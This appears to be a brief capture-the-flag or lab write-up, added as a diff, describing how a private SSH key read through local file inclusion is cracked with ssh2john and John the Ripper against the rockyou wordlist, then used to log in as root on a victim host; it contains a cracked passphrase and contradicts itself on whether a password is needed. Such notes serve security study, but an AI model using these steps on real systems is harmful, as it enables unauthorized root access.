@@ -1,0 +1,13 @@
+Able to get public and private key via LFI
+Then login via private key.
+
+* ssh2john id_rsa.key
+=> id_rsa.key:$ssh2$2d2d2d2d...
+
+* ssh2john id_rsa.key > hash
+* john hash --fork=25 -w=/usr/share/wordlists/rockyou.txt
+* john --show hash
+=> id_rsa.key:gustateamo
+ 
+We login with the private key, no password needed:
+* ssh -i id_rsa.key root@victim_ip with password gustateamo
